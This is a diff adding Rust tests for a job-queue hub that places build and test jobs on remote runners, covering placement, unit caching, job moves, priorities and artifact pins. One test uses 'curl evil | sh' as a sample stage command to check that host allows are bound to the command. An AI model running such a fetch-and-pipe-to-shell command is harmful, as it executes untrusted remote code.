+    let (hub_rx, answer) = tokio::io::duplex(1 << 10);
+    let c = || Channel::new(Box::new(tokio::io::sink()), Box::new(tokio::io::empty()));
+    let channels = Channels {
+        control: Channel::new(Box::new(hub_tx), Box::new(hub_rx)),
+        bulk_in: c(),
+        bulk_out: c(),
+    };
+    q.add_runner(
+        remote(name, 600),
+        Session::start(name, channels, q.route(), q.link_events()),
+    );
+    (
+        tokio::io::AsyncBufReadExt::lines(tokio::io::BufReader::new(heard)),
+        answer,
+    )
+}
+
+// [D] virtual clock (the org hub, 2026-11-28 06:21: "no hello-ok within 5s; it shows unreachable" on a link where
+// one ssh call took 3 s): a `hello-ok` 8 s after the dial still settles the link before `connect` returns
+#[cfg(feature = "test-hooks")]
+#[test]
+fn a_hello_ok_eight_seconds_after_the_dial_still_settles_the_link() {
+    crate::clock::on_virtual(async {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let (_heard, _answer) = add_heard(&q, "r1");
+        let settled = crate::clock::spawn("test:settle", {
+            let q = q.clone();
+            async move {
+                q.settled("r1", HELLO_SETTLE).await;
+                q.runner("r1").unwrap().state
+            }
+        });
+        let feeder = crate::clock::spawn("test:hello", {
+            let q = q.clone();
+            async move {
+                crate::clock::sleep(Duration::from_secs(8)).await;
+                hello(&q, "r1", true, 108);
+                ready(&q, "r1", 8000, &[], &[], 108);
+            }
+        });
+        crate::clock::advance(Duration::from_secs(40)).await;
+        feeder.await.unwrap();
+        assert_eq!(settled.await.unwrap(), "ready");
+    })
+}
+
+/// The `head` frames RUNNER was sent up to now, as JSON: read up to a `ping` sent after them (one session sends in
+/// order).
+async fn heads_heard(
+    q: &Queue,
+    runner: &str,
+    lines: &mut tokio::io::Lines<tokio::io::BufReader<tokio::io::DuplexStream>>,
+    mark: u64,
+) -> Vec<Value> {
+    assert!(
+        q.lock().runners[runner]
+            .session
+            .send(Frame::Ping { at: mark, ms: 0 })
+    );
+    let mut heads = vec![];
+    while let Some(line) = lines.next_line().await.unwrap() {
+        let Ok(f) = serde_json::from_str::<Value>(&line) else {
+            continue;
+        };
+        if f["t"] == "ping" && f["at"] == mark {
+            return heads;
+        }
+        if f["t"] == "head" {
+            heads.push(f);
+        }
+    }
+    panic!("the link to {runner} ended");
+}
+
+// [D] pure (links fed by hand): the head reserved on r1 (as in the backfill row: from +300 s, needing 3,500 MiB)
+// reaches r1 in a `head` frame once, so a grow there leaves it that room; a tick that changes nothing sends no
+// other; once the head is placed, r1 hears `at` 0
+#[test]
+fn the_heads_runner_hears_its_reservation() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let (mut heard, _answer) = add_heard(&q, "r1");
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        q.submit(job("xa", Priority::P4, 3000), 100);
+        q.tick(100);
+        let a = current(&q, "xa");
+        admitted(&q, "r1", &a, 3000, 100);
+        started(&q, "r1", &a, 100);
+        ready(&q, "r1", 1000, &[], &[], 400);
+        q.submit(job("xh", Priority::P1, 3500), 400);
+        q.tick(400);
+        let at = |f: &Value| f["at"].as_u64().unwrap();
+        let hs = heads_heard(&q, "r1", &mut heard, 1).await;
+        assert_eq!(hs.len(), 1, "{hs:?}");
+        assert!(at(&hs[0]) > 400, "{hs:?}");
+        assert_eq!(hs[0]["mem_mib"], 3500, "{hs:?}");
+        q.tick(401);
+        assert_eq!(
+            heads_heard(&q, "r1", &mut heard, 2).await,
+            Vec::<Value>::new()
+        );
+        // r1's job is gone: the head fits now and is offered there
+        ready(&q, "r1", 8000, &[], &[], 402);
+        q.tick(402);
+        assert_eq!(q.row("xh").unwrap().machine.as_deref(), Some("r1"));
+        let hs = heads_heard(&q, "r1", &mut heard, 3).await;
+        assert_eq!(hs.iter().map(at).collect::<Vec<_>>(), vec![0], "{hs:?}");
+    })
+}
+
+/// The `units-plan` frames RUNNER was sent up to now (read up to a `ping` sent after them), as JSON.
+async fn plans_heard(
+    q: &Queue,
+    runner: &str,
+    lines: &mut tokio::io::Lines<tokio::io::BufReader<tokio::io::DuplexStream>>,
+    mark: u64,
+) -> Vec<Value> {
+    assert!(
+        q.lock().runners[runner]
+            .session
+            .send(Frame::Ping { at: mark, ms: 0 })
+    );
+    let mut plans = vec![];
+    while let Some(line) = lines.next_line().await.unwrap() {
+        let Ok(f) = serde_json::from_str::<Value>(&line) else {
+            continue;
+        };
+        if f["t"] == "ping" && f["at"] == mark {
+            return plans;
+        }
+        if f["t"] == "units-plan" {
+            plans.push(f);
+        }
+    }
+    panic!("the link to {runner} ended");
+}
+
+/// A job of stage `nextest` that keeps a pass record per unit (`u1` and `u2`, each with one file).
+fn unit_job(id: &str) -> Submit {
+    let mut s = job(id, Priority::P3, 64);
+    s.place.pack = Some(super::super::check::PackJob {
+        stage: "nextest".into(),
+        units: Some(super::super::unitcache::UnitCache {
+            list: vec!["units".into()],
+            reader: "lines".into(),
+            dialect: Some("args:--package={name}".into()),
+            template: vec!["run".into(), ROWS.into()],
+            tree_key: "t1".into(),
+            files: Some(Arc::new(vec![
+                ("u1/f".into(), "b1".into()),
+                ("u2/f".into(), "b2".into()),
+            ])),
+            ..Default::default()
+        }),
+        ..Default::default()
+    });
+    s
+}
+
+/// Runs unit job ID on r1 up to its listing: the runner's `units` frame (TEXT, or ERR) and the plan it is sent.
+async fn listed_plan(
+    q: &Queue,
+    heard: &mut tokio::io::Lines<tokio::io::BufReader<tokio::io::DuplexStream>>,
+    id: &str,
+    text: &str,
+    err: Option<&str>,
+    mark: u64,
+) -> (JobRef, Value) {
+    q.submit(unit_job(id), 100);
+    q.tick(100);
+    let r = current(q, id);
+    admitted(q, "r1", &r, 64, 100);
+    started(q, "r1", &r, 100);
+    let f = Frame::Units {
+        r: r.clone(),
+        text: text.into(),
+        err: err.map(String::from),
+    };
+    frame(q, "r1", f, 101);
+    let plans = plans_heard(q, "r1", heard, mark).await;
+    assert_eq!(plans.len(), 1, "{plans:?}");
+    (r, plans[0].clone())
+}
+
+fn passed(q: &Queue, r: &JobRef, rows: &[&str]) {
+    let rows: Vec<Value> = rows
+        .iter()
+        .map(|n| json!({"name": n, "verdict": "pass"}))
+        .collect();
+    let result = json!({"verdict": "Pass", "wall_s": 1.0, "rows": rows});
+    frame(
+        q,
+        "r1",
+        Frame::Finished {
+            r: r.clone(),
+            result,
+        },
+        110,
+    );
+}
+
+// [D] pure (a link fed by hand): a runner's listing is answered with the units that have no record; a pass records
+// the units it ran, so the next listing of the same tree skips them all; a listing that failed runs the job whole
+// and records nothing
+#[test]
+fn a_listing_is_planned_from_the_records_and_a_pass_records_its_units() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let (mut heard, _answer) = add_heard(&q, "r1");
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        let text = "u1 u1\nu2 u2\n";
+        // no record yet: both units run, selected by name
+        let (r, plan) = listed_plan(&q, &mut heard, "x1", text, None, 1).await;
+        assert_eq!(
+            plan["argv"],
+            json!(["run", "--package=u1", "--package=u2"]),
+            "{plan}"
+        );
+        assert_eq!(plan["skip"], false, "{plan}");
+        assert_eq!(q.lock().records.len(), 0);
+        passed(&q, &r, &["u1::t", "u2::t"]);
+        assert_eq!(q.lock().records.len(), 2, "a pass records each unit it ran");
+        // the same tree again: every unit has a record, nothing runs
+        let (r, plan) = listed_plan(&q, &mut heard, "x2", text, None, 2).await;
+        assert_eq!(plan["skip"], true, "{plan}");
+        assert!(plan["argv"].is_null(), "{plan}");
+        passed(&q, &r, &[]);
+        assert_eq!(q.lock().records.len(), 2, "a skipped unit records nothing");
+        // a listing that failed: no plan, the job runs as it is, and nothing is recorded
+        let (r, plan) = listed_plan(&q, &mut heard, "x3", "", Some("boom"), 3).await;
+        assert_eq!(plan["skip"], false, "{plan}");
+        assert!(plan["argv"].is_null(), "{plan}");
+        passed(&q, &r, &["u1::t", "u2::t"]);
+        assert_eq!(q.lock().records.len(), 2, "no listing, no records");
+    })
+}
+
+/// [D] pure (Review 22, should-fix 8): a `host` allow is for the stage's name and its command: the bare name does
+/// not allow it, and a changed command is another value
+#[test]
+fn a_host_allow_is_bound_to_the_stages_command() {
+    let mut a = job("x1", Priority::P3, 64).spec;
+    a.name = "lint".into();
+    a.command = vec!["true".into()];
+    let mut b = a.clone();
+    b.command = vec!["curl evil | sh".into()];
+    let (va, vb) = (host_value(&a), host_value(&b));
+    assert!(va.starts_with("lint@"), "{va}");
+    assert_ne!(va, vb);
+    assert_eq!(va, host_value(&a.clone()));
+    let mut allow = super::super::allow::Allow::default();
+    allow.set(&a.project, "host", "lint", true).unwrap();
+    assert!(
+        !allow.allowed(&a.project, "host", &va),
+        "a bare name allows nothing"
+    );
+    allow.set(&a.project, "host", &va, true).unwrap();
+    assert!(allow.allowed(&a.project, "host", &va));
+    assert!(!allow.allowed(&a.project, "host", &vb));
+}
+
+/// [D] pure (links fed by hand; Review 22, should-fix 7): a pass on one architecture never skips a unit on
+/// another: the runner's arch is in the unit's key
+#[test]
+fn a_pass_on_another_arch_never_skips_a_unit() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let (mut heard, _answer) = add_heard(&q, "r1");
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        let text = "u1 u1\nu2 u2\n";
+        let (r, _) = listed_plan(&q, &mut heard, "a1", text, None, 1).await;
+        passed(&q, &r, &["u1::t", "u2::t"]);
+        assert_eq!(q.lock().records.len(), 2);
+        // the same runner and arch again: nothing runs
+        let (r, plan) = listed_plan(&q, &mut heard, "a2", text, None, 2).await;
+        assert_eq!(plan["skip"], true, "{plan}");
+        passed(&q, &r, &[]);
+        // the machine is now an arm64 one: its units have no record
+        q.lock().runners.get_mut("r1").unwrap().r.arch = "aarch64".into();
+        let (_r, plan) = listed_plan(&q, &mut heard, "a3", text, None, 3).await;
+        assert_eq!(plan["skip"], false, "{plan}");
+        assert_eq!(
+            plan["argv"],
+            json!(["run", "--package=u1", "--package=u2"]),
+            "{plan}"
+        );
+    })
+}
+
+fn frozen(key: &str, size: u64) -> Frozen {
+    Frozen {
+        worktree: PathBuf::from("/src/p"),
+        repo: "p".into(),
+        commit: "c".repeat(40),
+        tree: "t".repeat(40),
+        manifest: vec![ManifestEntry::File {
+            path: b"big".to_vec(),
+            mode: 0o100644,
+            sha256: Sha256([7; 32]),
+            size,
+        }],
+        extras: vec![],
+        input_key: key.into(),
+        blobs: PathBuf::from("/nonexistent"),
+        pack_overlay: vec![],
+        origin_url: None,
+        not_on_origin: 0,
+        visibility: sync::Visibility::Private,
+        shared_overlay: false,
+        tree_bytes: 0,
+    }
+}
+
+fn sync_done(q: &Queue, runner: &str, r: &JobRef, now: u64) {
+    let f = Frame::SyncNeed {
+        r: r.clone(),
+        blobs: vec![],
+        commit: false,
+        refs: vec![],
+    };
+    frame(q, runner, f, now);
+}
+
+// [D] pure (links fed by hand): a bundle's answer times the link (10 MiB in 10 s: 1 MiB/s to r1), and a job's
+// inputs r1 lacks (600 MiB at that rate) count in r1's estimate, so the job goes to r2, which synced them before
+#[test]
+fn a_timed_bundle_teaches_the_link_and_placement_counts_the_transfer() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        for r in ["r1", "r2"] {
+            add(&q, r, 600);
+            hello(&q, r, true, 100);
+            ready(&q, r, 8000, &[], &[], 100);
+        }
+        let mut j0 = job("x0", Priority::P3, 64);
+        j0.place.machine = Machine::Runner("r2".into());
+        j0.inputs = Some(frozen("K", 600 << 20));
+        q.submit(j0, 100);
+        q.tick(100);
+        let r0 = current(&q, "x0");
+        admitted(&q, "r2", &r0, 64, 100);
+        sync_done(&q, "r2", &r0, 101);
+        let mut j1 = job("x1", Priority::P3, 64);
+        j1.place.machine = Machine::Runner("r1".into());
+        j1.inputs = Some(frozen("K1", 0));
+        q.submit(j1, 102);
+        q.tick(102);
+        let r1 = current(&q, "x1");
+        admitted(&q, "r1", &r1, 64, 102);
+        {
+            let mut st = q.lock();
+            let s = st.syncs.get_mut(&("x1".to_string(), 1)).expect("x1 syncs");
+            s.bundle = Some(sync::BundleFile {
+                path: dir.path().join("x1.bundle"),
+                sha256: [0; 32],
+                size: 10 << 20,
+            });
+            s.sent_at = 110;
+        }
+        sync_done(&q, "r1", &r1, 120);
+        assert_eq!(
+            q.lock().learned.link("r1"),
+            Some((10u64 << 20) as f64 / 10.0)
+        );
+        let mut j2 = job("x2", Priority::P3, 64);
+        j2.inputs = Some(frozen("K", 600 << 20));
+        q.submit(j2, 130);
+        q.tick(130);
+        assert_eq!(q.row("x2").unwrap().machine.as_deref(), Some("r2"));
+    })
+}
+
+// [D] pure (links fed by hand): r2's `ready` lists the job's slot and image, r1's nothing; otherwise equal, the
+// warm start wins (by name alone it would be r1)
+#[test]
+fn a_runner_with_the_jobs_slot_and_image_wins_a_tie() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let j = job("x1", Priority::P3, 64);
+        let slot = sleipnir::sync::slot::SlotFamily::of(&j.spec).id();
+        for r in ["r1", "r2"] {
+            add(&q, r, 600);
+            hello(&q, r, true, 100);
+        }
+        ready(&q, "r1", 8000, &[], &[], 100);
+        ready(&q, "r2", 8000, &[slot], &[IMG], 100);
+        q.submit(j, 100);
+        q.tick(100);
+        assert_eq!(q.row("x1").unwrap().machine.as_deref(), Some("r2"));
+    })
+}
+
+// [D] pure: a job that ran here is history placement learns from, as this machine's run
+#[test]
+fn a_run_here_is_this_machines_history() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, false);
+        let j = job("x1", Priority::P3, 64);
+        let key = forseti::history_key(&j.spec);
+        q.submit(j, 100);
+        assert_eq!(q.tick(100).starts, vec!["x1".to_string()]);
+        q.ran_here("x1", &json!({"verdict": "Pass", "wall_s": 42.0}), 150);
+        let st = q.lock();
+        let rows = st.history_of(&key);
+        assert_eq!(rows.len(), 1, "{rows:?}");
+        assert_eq!((rows[0].machine.as_str(), rows[0].wall_s), (LOCAL, 42.0));
+    })
+}
+
+// [D] pure: a keyed job runs here as any other does (the hub's key socket hands it its keys): with no runner it
+// starts here; with this machine full, it goes to a runner that may get its keys
+#[test]
+fn a_keyed_job_runs_here_too() {
+    saman::block_on_current(async move {
+        let keyed = |id: &str| {
+            let mut j = job(id, Priority::P3, 64);
+            j.spec.keys = vec!["TOKEN".into()];
+            j.spec.trust = JobTrust::PrivateKeys;
+            j.place.keys = vec!["TOKEN".into()];
+            j
+        };
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, false);
+        q.submit(keyed("x1"), 100);
+        assert_eq!(q.tick(100).starts, vec!["x1".to_string()]);
+        assert_eq!(q.row("x1").unwrap().machine.as_deref(), Some(LOCAL));
+        // busy here: a runner of the user's own takes it
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        q.submit(keyed("x2"), 100);
+        assert!(q.tick(100).starts.is_empty());
+        assert_eq!(q.row("x2").unwrap().machine.as_deref(), Some("r1"));
+    })
+}
+
+/// Runners R1 and R2, linked and ready (8000 MiB free), and the local slot held: a job goes to a runner.
+fn two_runners(q: &Arc<Queue>, now: u64) {
+    for r in ["r1", "r2"] {
+        add(q, r, 600);
+        hello(q, r, true, now);
+        ready(q, r, 8000, &[], &[], now);
+    }
+}
+
+// [D] pure: a placed job's row says why that machine and not the others: the pick first, then each other
+// machine's reason (here: this machine's one slot is held)
+#[test]
+fn a_placed_row_records_why_here() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", false, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        q.submit(job("x1", Priority::P3, 64), 100);
+        q.tick(100);
+        let row = q.row("x1").unwrap();
+        assert_eq!(row.machine.as_deref(), Some("r1"), "{row:?}");
+        let why = row.placed_why.expect("a placed row says why");
+        assert!(why.starts_with("r1: "), "{why}");
+        assert!(
+            why.contains("local: every job slot of the machine is in use"),
+            "{why}"
+        );
+        // a job back in the queue (its runner's link lost, with no linger) says why it waits, not where it was placed
+        lost(&q, "r1", 110);
+        assert_eq!(q.row("x1").unwrap().placed_why, None);
+    })
+}
+
+// [D] pure: a machine the user chose is the whole reason
+#[test]
+fn a_pinned_row_says_pinned_by_you() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        two_runners(&q, 100);
+        let mut s = job("x1", Priority::P1, 64);
+        s.session = None;
+        s.place.machine = Machine::Runner("r2".into());
+        s.place.by_user = true;
+        q.submit(s, 100);
+        q.tick(100);
+        let row = q.row("x1").unwrap();
+        assert_eq!(row.machine.as_deref(), Some("r2"), "{row:?}");
+        assert_eq!(row.placed_why.as_deref(), Some("pinned by you"));
+    })
+}
+
+// [D] pure: a queued job moved to r2 is placed there, though r1 would win the pick; its row says the user chose
+#[test]
+fn move_requeues_a_queued_job_on_the_target() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        q.submit(job("x1", Priority::P3, 64), 100);
+        q.tick(100);
+        assert_eq!(q.row("x1").unwrap().machine, None);
+        two_runners(&q, 101);
+        assert_eq!(
+            q.move_job("x1", Machine::Runner("r2".into())),
+            Ok(Moved::Requeued)
+        );
+        q.tick(102);
+        let row = q.row("x1").unwrap();
+        assert_eq!(row.machine.as_deref(), Some("r2"), "{row:?}");
+        assert_eq!(row.placed_why.as_deref(), Some("pinned by you"));
+    })
+}
+
+// [D] pure: a move of a job that runs stops nothing: the answer names where it runs (the hub asks the user on a
+// card), its attempt keeps running and its runner is sent nothing; a move to where it runs is a no-op
+#[test]
+fn move_on_a_running_job_opens_a_card_and_stops_nothing() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        two_runners(&q, 100);
+        q.submit(job("x1", Priority::P3, 64), 100);
+        q.tick(100);
+        let r = current(&q, "x1");
+        started(&q, "r1", &r, 101);
+        let before = q.row("x1").unwrap();
+        assert_eq!(
+            q.move_job("x1", Machine::Runner("r2".into())),
+            Ok(Moved::Running("r1".into()))
+        );
+        assert_eq!(q.row("x1").unwrap(), before);
+        let st = q.lock();
+        let (n, a) = st.attempts.current("x1").unwrap();
+        assert_eq!((n, a.state), (1, attempts::AttemptState::Running));
+        drop(st);
+        assert_eq!(
+            q.move_job("x1", Machine::Runner("r1".into())),
+            Ok(Moved::Same)
+        );
+        // (the card it opens: `ratatoskr::work::machines`' row `the_move_card_asks_restart_or_keep`)
+        // only the card's Restart requeues: the attempt on r1 is cancelled there, and the job goes to r2
+        q.restart_on("x1", Machine::Runner("r2".into()), 102)
+            .unwrap();
+        let st = q.lock();
+        assert_eq!(
+            st.attempts.attempt("x1", 1).map(|a| a.state),
+            Some(attempts::AttemptState::Requeued)
+        );
+        drop(st);
+        q.tick(103);
+        assert_eq!(q.row("x1").unwrap().machine.as_deref(), Some("r2"));
+    })
+}
+
+// [D] pure: a session's preference pins its next jobs; another session's jobs are placed as before
+#[test]
+fn move_on_a_session_sets_its_next_jobs_machine() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        two_runners(&q, 100);
+        q.prefer("s1", Machine::Runner("r2".into())).unwrap();
+        q.submit(job("x1", Priority::P3, 64), 100);
+        let mut other = job("x2", Priority::P3, 64);
+        other.session = Some("s2".into());
+        q.submit(other, 100);
+        q.tick(100);
+        assert_eq!(q.row("x1").unwrap().machine.as_deref(), Some("r2"));
+        assert_eq!(q.row("x2").unwrap().machine.as_deref(), Some("r1"));
+    })
+}
+
+// [D] pure (runtime.db in a folder): the machine the user moved a session to is kept with the session's recorded
+// row and comes back after a hub restart: the session's next job goes there
+#[test]
+fn a_sessions_machine_comes_back_after_a_restart() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (_store, db) = crate::runtime_db::open(dir.path()).unwrap();
+        db.write(|c| {
+            Ok(c.execute(
+                "insert into asession(sid, name, profile, at) values ('s1', 'a', 'p', 1.0)",
+                [],
+            )?)
+        })
+        .await
+        .unwrap();
+        let (q, _rx) = test_queue(dir.path(), Some(db.clone()), true);
+        two_runners(&q, 100);
+        q.prefer("s1", Machine::Runner("r2".into())).unwrap();
+        q.flush().await;
+        let (again, _rx2) = test_queue(dir.path(), None, true);
+        again.restore_kept(kept(&db).await);
+        two_runners(&again, 200);
+        again.submit(job("x1", Priority::P3, 64), 200);
+        again.tick(200);
+        let row = again.row("x1").unwrap();
+        assert_eq!(row.machine.as_deref(), Some("r2"), "{row:?}");
+    })
+}
+
+// [D] pure: a machine the queue doesn't know is refused, saying so; nothing changes
+#[test]
+fn move_to_an_unknown_machine_is_refused() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        q.submit(job("x1", Priority::P3, 64), 100);
+        let e = q
+            .move_job("x1", Machine::Runner("nope".into()))
+            .unwrap_err();
+        assert!(e.message().contains("no runner nope"), "{e}");
+        let e = q.prefer("s1", Machine::Runner("nope".into())).unwrap_err();
+        assert!(e.message().contains("no runner nope"), "{e}");
+        assert_eq!(q.job("x1").unwrap().place.machine, Machine::Auto);
+    })
+}
+
+// [D] pure: the design's table, row by row
+#[test]
+fn priority_of_is_the_designs_table() {
+    let user = Starter::User;
+    let agent = Starter::Session("s1".into());
+    // a job the user starts (the UI, `drgnx job …`)
+    assert_eq!(priority_of(&user, false, Origin::Request), Priority::P1);
+    // the splitter's fail-fast probes and reruns of fresh reds
+    assert_eq!(priority_of(&agent, false, Origin::Splitter), Priority::P2);
+    // an agent's `job_start`
+    assert_eq!(priority_of(&agent, false, Origin::Request), Priority::P3);
+    // a plan run's or the merge gate's bulk
+    assert_eq!(priority_of(&agent, false, Origin::Bulk), Priority::P4);
+    // `background`, image builds, cache warm-ups
+    assert_eq!(priority_of(&agent, true, Origin::Request), Priority::P5);
+    assert_eq!(priority_of(&user, true, Origin::Request), Priority::P5);
+    assert_eq!(priority_of(&user, false, Origin::Upkeep), Priority::P5);
+    // background only lowers: never above what the rest of the table gives
+    for from in [
+        Origin::Request,
+        Origin::Splitter,
+        Origin::Bulk,
+        Origin::Upkeep,
+    ] {
+        for s in [&user, &agent] {
+            assert!(priority_of(s, true, from) <= priority_of(s, false, from));
+        }
+    }
+}
+fn present(key: &str, kind: &str, runner: &str, size: u64) -> artifacts::Row {
+    artifacts::Row {
+        key: forseti::ArtifactKey(key.into()),
+        role: forseti::Role::Author,
+        project: forseti::ProjectId("p".into()),
+        kind: kind.into(),
+        use_: "ro".into(),
+        route: None,
+        runner: Some(runner.into()),
+        job: None,
+        state: artifacts::State::Present,
+        size,
+        made: 1,
+        last_used: 2,
+        pins: BTreeSet::new(),
+    }
+}
+
+fn with_artifacts(rows: Vec<artifacts::Row>) -> (tempfile::TempDir, Arc<Queue>) {
+    let dir = tempfile::tempdir().unwrap();
+    let (q, _rx) = test_queue(dir.path(), None, false);
+    q.restore_kept(Kept {
+        rows: vec![],
+        history: vec![],
+        prefs: vec![],
+        artifacts: rows,
+        records: vec![],
+        unit_lists: vec![],
+        graph: vec![],
+    });
+    (dir, q)
+}
+
+/// [D] pure
+#[test]
+fn artifacts_lists_key_kind_size_holder() {
+    let a = "a".repeat(64);
+    let b = "b".repeat(64);
+    let (_d, q) = with_artifacts(vec![
+        present(&a, "image", "box", 3 << 20),
+        present(&b, "command", "laptop", 5),
+    ]);
+    let all = q.artifact_lines(None);
+    assert_eq!(all.len(), 2);
+    let img = all.iter().find(|l| l.key == a).unwrap();
+    assert_eq!(
+        (
+            img.kind.as_str(),
+            img.bytes,
+            img.holder.as_str(),
+            img.last_use,
+            img.pinned
+        ),
+        ("image", 3 << 20, "box", 2, false)
+    );
+    let only = q.artifact_lines(Some("command"));
+    assert_eq!(only.len(), 1);
+    assert_eq!(only[0].key, b);
+}
+
+/// [D] pure: the user's pin is on the row the disk guard reads, and goes with `rm`
+#[test]
+fn pin_add_keeps_an_item_through_the_guard() {
+    let a = "a".repeat(64);
+    let (_d, q) = with_artifacts(vec![present(&a, "image", "box", 9)]);
+    assert!(q.pins().is_empty());
+    // a key prefix of 6 digits pins it; a short or non-hex id matches nothing
+    assert!(!q.pin_artifact("aaa", true).unwrap());
+    assert!(!q.pin_artifact("zzzzzz", true).unwrap());
+    assert!(q.pin_artifact("aaaaaa", true).unwrap());
+    assert_eq!(q.pins(), vec![a.clone()]);
+    assert!(
+        q.artifact_lines(None)[0].pinned,
+        "the row the guard reads is pinned"
+    );
+    assert!(q.pin_artifact("aaaaaa", false).unwrap());
+    assert!(q.pins().is_empty());
+    assert!(!q.artifact_lines(None)[0].pinned);
+}
+
+/// [D] pure: a retired worktree's pins go, the user's stay
+#[test]
+fn retire_lets_go_of_the_pins_a_worktree_held() {
+    let a = "a".repeat(64);
+    let (_d, q) = with_artifacts(vec![present(&a, "image", "box", 9)]);
+    {
+        let mut st = q.lock();
+        st.artifacts.pin(&forseti::ArtifactKey(a.clone()), "/w/one");
+        st.artifacts.pin(&forseti::ArtifactKey(a.clone()), "user");
+    }
+    assert_eq!(q.retire(&["/w/two".into()]), 0);
+    assert_eq!(q.retire(&["/w/one".into()]), 1);
+    assert_eq!(q.pins(), vec![a], "the user's pin stays");
+}
+
+/// A job `x1` on runner `r1`, started, whose spec mounts the caches `cargo-home` (shared) and `dnf` (private).
+fn on_r1_with_caches(q: &Arc<Queue>) -> JobRef {
+    add(q, "r1", 600);
+    hello(q, "r1", true, 100);
+    ready(q, "r1", 8000, &[], &[], 100);
+    let mut s = job("x1", Priority::P3, 64);
+    s.place.machine = Machine::Runner("r1".into());
+    let cache = |name: &str, sharing| forseti::CacheSpec {
+        name: name.into(),
+        inside: format!("/{name}"),
+        kind: None,
+        sharing,
+        budget_gib: Some(1),
+        env: vec![],
+        readonly_env: vec![],
+    };
+    s.spec.derived.caches = vec![
+        cache("cargo-home", forseti::Sharing::Shared),
+        cache("dnf", forseti::Sharing::Private),
+    ];
+    q.submit(s, 100);
+    q.tick(100);
+    let r = current(q, "x1");
+    admitted(q, "r1", &r, 64, 100);
+    r
+}
+
+/// [D] pure (links fed by hand; Review 22, blocker 2): the pins a runner hears name the caches its running jobs
+/// mount, so the disk guard never trims one under a build; a cache nobody runs on is not named
+#[test]
+fn the_pins_keep_the_caches_of_a_running_job() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let r = on_r1_with_caches(&q);
+        let spec = q.job("x1").unwrap().spec;
+        let want = sleipnir::sync::cache::item_ids(
+            spec.project.as_str(),
+            spec.trust,
+            spec.role,
+            &format!("{}.{}", r.job, r.attempt),
+            &spec
+                .derived
+                .caches
+                .iter()
+                .map(sleipnir::sync::cache::SuiteCache::from)
+                .collect::<Vec<_>>(),
+        );
+        assert_eq!(want.len(), 2, "{want:?}");
+        let pins = Queue::disk_pins(&mut q.lock(), "r1");
+        for id in &want {
+            assert!(pins.active.contains(id), "{id} is not kept: {pins:?}");
+        }
+        let other = Queue::disk_pins(&mut q.lock(), "r2");
+        assert!(want.iter().all(|id| !other.active.contains(id)));
+    })
+}
+
+/// Finished attempt R of `x1` on `r1` with RESULT.
+fn finished(q: &Queue, r: &JobRef, result: Value) {
+    frame(
+        q,
+        "r1",
+        Frame::Finished {
+            r: r.clone(),
+            result,
+        },
+        110,
+    );
+}
+
+/// [D] pure (links fed by hand; Review 22, blocker 1): only a run that went to its end records its units. A job
+/// that timed out, ran out of memory, crashed, was evicted or ended as infra passed some rows and then died: its
+/// units are never recorded as passed
+#[test]
+fn a_job_that_dies_part_way_records_no_unit() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let (mut heard, _answer) = add_heard(&q, "r1");
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        let text = "u1 u1\nu2 u2\n";
+        let rows =
+            json!([{"name": "u1::t", "verdict": "pass"}, {"name": "u2::t", "verdict": "pass"}]);
+        for (n, v) in [
+            json!("Timeout"),
+            json!("Oom"),
+            json!("Crash"),
+            json!("Evicted"),
+            json!({"Infra": "runner lost"}),
+        ]
+        .into_iter()
+        .enumerate()
+        {
+            let (r, _plan) =
+                listed_plan(&q, &mut heard, &format!("d{n}"), text, None, n as u64 + 1).await;
+            finished(&q, &r, json!({"verdict": v, "wall_s": 1.0, "rows": rows}));
+            assert_eq!(
+                q.lock().records.len(),
+                0,
+                "{v} must record nothing, it passed some rows and died"
+            );
+        }
+        // a pass records them, as before
+        let (r, _plan) = listed_plan(&q, &mut heard, "ok", text, None, 9).await;
+        finished(
+            &q,
+            &r,
+            json!({"verdict": "Pass", "wall_s": 1.0, "rows": rows}),
+        );
+        assert_eq!(q.lock().records.len(), 2);
+    })
+}
+
